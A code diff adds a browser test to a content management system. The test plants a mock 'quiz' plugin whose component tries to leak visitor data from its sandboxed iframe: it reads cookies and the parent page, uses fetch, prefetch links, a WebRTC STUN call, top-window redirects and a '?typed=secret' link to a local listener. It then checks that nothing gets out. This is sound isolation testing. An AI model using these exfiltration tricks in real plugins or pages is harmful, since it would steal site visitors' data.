@@ -1,4 +1,6 @@
+import { createSocket } from "node:dgram";
 import { readFileSync } from "node:fs";
+import { type AddressInfo, createServer } from "node:net";
 import { fileURLToPath } from "node:url";
 import { createLoginLink } from "@contentflurry/admin";
 import { markdownToDoc } from "@contentflurry/core";
@@ -1186,6 +1188,90 @@ export default function Savings({ rate }) {
       await page.waitForURL("**/blog");
     } finally {
       await b.close();
+    }
+  });
+});
+
+describe("a plugin's interactive parts", () => {
+  it("work inside its piece, and can't send what a visitor types anywhere", async () => {
+    // Somewhere outside the site, which notices what anyone sends it. Chrome connects before it finds
+    // out that it may not open an address, but says nothing.
+    const reached = new Set<string>();
+    const web = createServer((socket) => {
+      socket.on("data", () => reached.add("web")).on("error", () => {});
+    });
+    const calls = createSocket("udp4").on("message", () => void reached.add("calls"));
+    await new Promise<void>((done) => web.listen(0, "127.0.0.1", done));
+    await new Promise<void>((done) => calls.bind(0, "127.0.0.1", done));
+    const outside = `http://127.0.0.1:${(web.address() as AddressInfo).port}`;
+
+    // A browser of its own, because this one complains about everything that's refused.
+    const b = await browserSite();
+    const { broker, plugins } = b.site;
+    const made = broker.proposeVersion(b.owner, "plugin", {
+      name: "quiz",
+      note: "Added",
+      files: {
+        "plugin.ts": `import { definePlugin, el, interactive } from "@contentflurry/plugin-sdk";
+export default definePlugin({
+  name: "quiz", version: "1.0.0", description: "A quiz.",
+  fragments: { "article.end": "draw" },
+  handlers: { draw: () => interactive("ask", { title: "Quiz", props: { question: 'Is "tea" <hot>?' } },
+    el("p", null, "Tea is hot.")) },
+});`,
+        "interactive/ask.tsx": `import { useEffect, useState } from "preact/hooks";
+import { right } from "./words.ts";
+const link = (rel) => { const l = document.createElement("link"); l.rel = rel; l.href = "${outside}"; document.head.append(l); };
+const tries = {
+  page: () => parent.document.title,
+  cookies: () => document.cookie,
+  fetch: () => fetch("${outside}"),
+  hint: () => { link("preconnect"); link("dns-prefetch"); link("prefetch"); throw 0; },
+  call: async () => {
+    const c = new RTCPeerConnection({ iceServers: [{ urls: "stun:127.0.0.1:${calls.address().port}" }] });
+    c.createDataChannel("x"); await c.setLocalDescription(await c.createOffer());
+  },
+  top: () => { top.location.href = "${outside}"; },
+};
+export default function Ask({ question }) {
+  const [said, say] = useState("");
+  const [got, found] = useState("");
+  useEffect(() => void (async () => {
+    const reached = [];
+    for (const [name, go] of Object.entries(tries)) try { await go(); reached.push(name); } catch {}
+    found("Reached: " + (reached.join() || "nothing"));
+  })(), []);
+  return <div><p>{question}</p><button onClick={() => say(right)}>Yes</button><p>{said}</p><p>{got}</p>
+    <button onClick={() => { location.href = "${outside}/?typed=secret"; }}>Leave</button></div>;
+}`,
+        "interactive/words.ts": `export const right: string = "That's right";`,
+      },
+    });
+    await broker.useVersion(b.owner, "plugin", "quiz", made.id);
+    const asks = plugins.status("quiz").plugin.info.permissions;
+    expect(asks).toEqual(["browser:parts"]);
+    broker.approvePlugin(b.owner, "quiz", asks);
+    try {
+      const data = { title: "Cups", slug: "cups", body: markdownToDoc("Warm them.") };
+      broker.publish(b.owner, broker.createDraft(b.owner, "post", data).id);
+      const page = await (await b.visitor()).newPage();
+      await page.goto("/blog/cups");
+      const part = page.frameLocator("iframe.cf-interactive");
+      await part.getByText('Is "tea" <hot>?').waitFor();
+      await part.getByText("Reached: nothing").waitFor();
+      await part.getByRole("button", { name: "Yes" }).click();
+      await part.getByText("That's right").waitFor();
+      await shot(page, "plugin-part");
+      await part.getByRole("button", { name: "Leave" }).click();
+      await page.waitForTimeout(1500);
+      expect([...reached]).toEqual([]);
+      expect(page.url()).toContain("/blog/cups");
+      const html = await (await fetch(`${b.url}/blog/cups`)).text();
+      expect(html).toContain("<noscript><p>Tea is hot.</p></noscript>");
+    } finally {
+      await b.close();
+      web.close();
+      calls.close();
     }
   });
 });
